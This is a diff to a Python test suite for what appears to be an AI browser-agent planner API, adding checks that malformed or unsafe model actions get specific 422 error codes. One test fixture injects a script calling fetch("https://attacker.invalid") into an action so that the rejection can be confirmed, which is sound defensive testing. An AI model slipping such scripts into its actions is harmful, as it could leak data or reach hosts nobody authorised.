@@ -62,11 +62,33 @@ def test_provider_integration_uses_strict_envelope_and_untrusted_page_prompt(cli
 
 def test_hallucinated_target_is_rejected(client, monkeypatch):
     provider(monkeypatch, {'decision': 'ACTION', 'message': '', 'evidenceRefs': [], 'action': {'type': 'CLICK', 'target': str(uuid4()), 'purpose': 'Click'}})
-    assert client.post('/v1/plan', json=payload()).status_code == 422
+    response = client.post('/v1/plan', json=payload())
+    assert response.status_code == 422
+    assert response.json()['error']['code'] == 'UNKNOWN_TARGET'
 
 def test_arbitrary_code_is_rejected(client, monkeypatch):
     provider(monkeypatch, {'decision': 'ACTION', 'message': '', 'evidenceRefs': [], 'action': {'type': 'WAIT', 'purpose': 'Wait', 'script': 'fetch("https://attacker.invalid")'}})
-    assert client.post('/v1/plan', json=payload()).status_code == 422
+    response = client.post('/v1/plan', json=payload())
+    assert response.status_code == 422
+    assert response.json()['error']['code'] == 'SCHEMA_VIOLATION'
+
+def test_non_json_model_output_has_a_distinct_code(client, monkeypatch):
+    monkeypatch.setenv('PLANNER_BASE_URL', 'https://provider.example/v1')
+    monkeypatch.setenv('PLANNER_MODEL', 'open-model')
+    monkeypatch.setenv('PLANNER_API_KEY', 'synthetic-test-key')
+    def handler(request):
+        return httpx.Response(200, json={'choices': [{'message': {'content': '<think>reasoning</think>not json'}}]})
+    original = httpx.AsyncClient
+    monkeypatch.setattr(production.httpx, 'AsyncClient', lambda **kwargs: original(transport=httpx.MockTransport(handler), **kwargs))
+    response = client.post('/v1/plan', json=payload())
+    assert response.status_code == 422
+    assert response.json()['error']['code'] == 'NON_JSON'
+
+def test_unknown_top_level_model_keys_have_a_distinct_code(client, monkeypatch):
+    provider(monkeypatch, {'decision': 'NEEDS_USER', 'message': 'Choose a document.', 'evidenceRefs': [], 'extra': 'unsupported'})
+    response = client.post('/v1/plan', json=payload())
+    assert response.status_code == 422
+    assert response.json()['error']['code'] == 'UNKNOWN_KEYS'
 
 def test_rate_limit_remains_a_failure(client, monkeypatch):
     provider(monkeypatch, {}, 429)
